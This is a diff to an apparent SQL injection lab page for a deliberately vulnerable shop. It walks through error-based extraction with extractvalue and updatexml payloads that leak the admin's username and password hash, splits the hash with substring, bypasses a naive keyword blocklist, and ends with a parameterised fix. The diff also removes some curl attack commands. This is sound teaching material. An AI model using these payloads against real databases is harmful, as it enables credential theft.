@@ -14,13 +14,17 @@ guide-1-field: order
 guide-1-submit: default
 guide-2-field: order
 guide-2-submit: default
+guide-3-field: order
+guide-3-submit: default
+guide-4-field: order
+guide-4-submit: default
 guide-5-field: order
 guide-5-submit: default
 guide-1-why: The order number is pasted into the query unquoted. `extractvalue` fails on `~` as an XPath, and MySQL's error message quotes that text, now carrying `version()`; the page prints the error as it is.
 guide-2-why: The same trick with a subquery: the error now carries the admin's username and password hash, joined with `concat`. MySQL shows at most 32 characters of it.
-guide-3-why: The same request from the attacker box: `grep` pulls the database's error out of the page, and `sed` turns the HTML-escaped quote back into `'`.
-guide-4-why: `substring(password_hash, 26)` asks for the hash from character 26 on, so the part the first error cut off fits inside the 32 characters MySQL shows.
-guide-5-why: The naive fix blocks the word `extractvalue`. `updatexml` fails on an invalid XPath the same way and quotes it in the error, so the same hash comes out.
+guide-3-why: `substring(password_hash, 26)` asks for the hash from character 26 on, so the part the first error cut off fits inside the 32 characters MySQL shows.
+guide-4-why: The naive fix blocks the word `extractvalue`. `updatexml` fails on an invalid XPath the same way and quotes it in the error, so the same hash comes out.
+guide-5-why: Fixed accepts only five digits and binds the number as a parameter, so the payload never reaches the database and no error is shown.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html
 source: shop/src/variants/sqli-error-based
 ---
@@ -53,23 +57,16 @@ version is inside the error. Now ask for something worth stealing, the admin's u
 ```
 
 The error now holds `~admin:fa19d0b2cf866d5eb316667e6`. That is the start of the hash: MySQL shows
-**at most 32 characters** of the value. The trace strip below shows the query the shop ran.
+**at most 32 characters** of the value. Ask for the rest, from character 26 on:
 
-**2. The same attack from the attacker box.** First the beginning of the hash, then the rest, read
-from character 26 on:
-
-```attacker-terminal
-curl -s -G http://shop:3000/v/sqli-error-based/vulnerable/track --data-urlencode "order=10014 AND extractvalue(1, concat(0x7e, (SELECT concat(username, ':', password_hash) FROM users WHERE role = 'admin')))" | grep -o "XPATH syntax error: [^<]*" | sed "s/&#39;/'/g"
+```victim
+10014 AND extractvalue(1, concat(0x7e, (SELECT substring(password_hash, 26) FROM users WHERE role = 'admin')))
 ```
 
-```attacker-terminal
-curl -s -G http://shop:3000/v/sqli-error-based/vulnerable/track --data-urlencode "order=10014 AND extractvalue(1, concat(0x7e, (SELECT substring(password_hash, 26) FROM users WHERE role = 'admin')))" | grep -o "XPATH syntax error: [^<]*" | sed "s/&#39;/'/g"
-```
+`~1745a6e`: the last seven characters. Put the two halves together (the `~` is only a marker) and you
+have the whole MD5 hash, `fa19d0b2cf866d5eb316667e61745a6e`. The trace strip below shows each query the shop ran.
 
-Put the two halves together (the `~` is only a marker) and you have the whole MD5 hash:
-`fa19d0b2cf866d5eb316667e61745a6e`.
-
-**3. Naive fix.** Switch to *Naive fix* (press `2`) and try the payload again: "Your input contains
+**2. Naive fix.** Switch to *Naive fix* (press `2`) and try the payload again: "Your input contains
 forbidden words." Someone blocked `extractvalue`. MySQL has a twin function that does the same:
 
 ```victim
@@ -78,8 +75,13 @@ forbidden words." Someone blocked `extractvalue`. MySQL has a twin function that
 
 The same hash, in the same kind of error.
 
-**4. Fixed.** Switch to *Fixed* (press `3`) and try the payloads: each is refused with "Order numbers
-have five digits." and no database error appears. `10014` still shows the order.
+**3. Fixed.** Switch to *Fixed* (press `3`) and try the payload again:
+
+```victim
+10014 AND updatexml(1, concat(0x7e, (SELECT concat(username, ':', password_hash) FROM users WHERE role = 'admin')), 1)
+```
+
+"Order numbers have five digits.", and no database error appears. `10014` still shows the order.
 
 ## Why
 
